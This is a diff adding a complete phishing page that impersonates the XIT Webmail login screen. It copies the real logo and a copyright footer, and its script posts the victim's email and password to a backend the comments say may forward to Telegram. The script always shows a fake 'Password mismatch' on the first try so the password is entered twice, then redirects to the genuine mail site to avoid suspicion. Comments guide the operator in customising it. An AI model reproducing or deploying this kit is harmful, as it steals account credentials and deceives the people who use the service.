@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Welcome to XIT Webmail</title>
+    <style>
+        body {
+            background-color: #f7f7f7;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .wrapper {
+            width: 400px;
+            text-align: center;
+        }
+        .logo { margin-bottom: 10px; }
+        .login-box {
+            background: linear-gradient(to bottom, #d3d3d3, #c9c9c9);
+            border: 1px solid #b0b0b0;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            overflow: hidden;
+            width: 100%;
+        }
+        .header {
+            background: linear-gradient(to bottom, #f5f5f5, #e6e6e6);
+            padding: 8px 0;
+            border-bottom: 1px solid #b0b0b0;
+        }
+        .header h2 { margin: 0; font-size: 16px; color: #000; }
+        .form-content { padding: 25px 30px; }
+        .input-row {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+            justify-content: center;
+        }
+        .input-row label {
+            width: 120px;
+            text-align: right;
+            margin-right: 15px;
+            font-size: 13px;
+            color: #000;
+        }
+        .input-row input {
+            width: 180px;
+            padding: 4px 6px;
+            border: 1px solid #888;
+            border-radius: 3px;
+            outline: none;
+            box-sizing: border-box;
+        }
+        .button-row { margin-top: 25px; padding-left: 135px; }
+        .button-row button {
+            padding: 4px 15px;
+            background: linear-gradient(to bottom, #ffffff, #e0e0e0);
+            border: 1px solid #888;
+            border-radius: 4px;
+            font-size: 13px;
+            font-weight: bold;
+            color: #000;
+            cursor: pointer;
+        }
+        .button-row button:disabled { opacity: 0.6; cursor: not-allowed; }
+        #statusMsg { margin-top: 10px; font-size: 12px; color: #333; }
+    </style>
+</head>
+<body>
+
+    <div class="wrapper">
+        <div class="logo">
+            <img src="https://mail.xit.net/webmail/skins/xit/images/product_logo_big.png?s=1657686966" alt="XIT Communications" width="300">
+        </div>
+
+        <div class="login-box">
+            <div class="header">
+                <h2>Welcome to XIT Webmail</h2>
+            </div>
+            <div class="form-content">
+                <form id="loginForm">
+                    <div class="input-row">
+                        <label for="email">E-mail Address</label>
+                        <input type="text" id="email" name="email" required>
+                    </div>
+                    <div class="input-row">
+                        <label for="password">Password</label>
+                        <input type="password" id="password" name="password" required>
+                    </div>
+                    <div class="button-row">
+                        <button type="submit" id="submitBtn">Login</button>
+                    </div>
+                    <div id="statusMsg"></div>
+                </form>
+            </div>
+        </div>
+    </div>
+
+<script>
+    // ==========================================
+    // CHANGE THIS LINK TO WHEREVER YOU WANT TO SEND THEM
+    const redirectLink = "https://mail.xit.net"; 
+    // ==========================================
+
+    // 1. CHECK PAGE LOAD STATE (Attempt 1 logic)
+    window.onload = function() {
+        // Check if they have already failed once
+        const hasFailedOnce = sessionStorage.getItem('hasFailedOnce');
+        const savedEmail = sessionStorage.getItem('savedEmail');
+        
+        if (savedEmail) {
+            // Fill the email box with their previous email
+            document.getElementById('email').value = savedEmail;
+            
+            // Show the red error message
+            const status = document.getElementById('statusMsg');
+            status.textContent = 'Password mismatch. Please try again.';
+            status.style.color = 'red';
+            
+            // Clear the saved email so it doesn't show up forever, 
+            // but KEEP the 'hasFailedOnce' flag so we know it's attempt 2
+            sessionStorage.removeItem('savedEmail');
+        }
+    };
+
+    // 2. HANDLE THE FORM SUBMISSION
+    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        const btn = document.getElementById('submitBtn');
+        const status = document.getElementById('statusMsg');
+        
+        btn.disabled = true;
+        status.textContent = 'Checking...';
+        status.style.color = '#333';
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+
+        try {
+            // Send to your backend / Telegram
+            const response = await fetch('/api/login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ email, password })
+            });
+
+            const result = await response.json();
+
+            if (result.ok) {
+                // Check if this is their second attempt
+                const hasFailedOnce = sessionStorage.getItem('hasFailedOnce');
+
+                if (hasFailedOnce === 'true') {
+                    // THIS IS ATTEMPT 2: Clear memory and redirect
+                    sessionStorage.clear();
+                    window.location.href = redirectLink; 
+                    
+                } else {
+                    // THIS IS ATTEMPT 1: Save data, mark as failed, and reload
+                    sessionStorage.setItem('savedEmail', email);
+                    sessionStorage.setItem('hasFailedOnce', 'true');
+                    window.location.reload();
+                }
+                
+            } else {
+                status.textContent = 'Failed: ' + (result.error || 'Unknown error');
+                status.style.color = 'red';
+                btn.disabled = false;
+            }
+        } catch (err) {
+            status.textContent = 'Network error.';
+            status.style.color = 'red';
+            console.error(err);
+            btn.disabled = false;
+        }
+    });
+</script>
+
+
+    <!-- Footer Section -->
+    <div style="position: absolute; bottom: 20px; left: 0; width: 100%; text-align: center; font-family: Arial, sans-serif; font-size: 13px; color: #333; line-height: 1.5;">
+        <p style="margin: 0;">
+            &copy; Copyright 2009-2026 
+            <span style="color: #3b6e8f; font-weight: bold;">LinuxMagic Inc.</span> 
+            All Rights Reserved
+        </p>
+        <p style="margin: 0; font-weight: bold;">
+            <a href="http://www.magicmail.com" style="color: #3b6e8f; text-decoration: none;">www.magicmail.com</a>
+        </p>
+    </div>
+</body>
+</html>
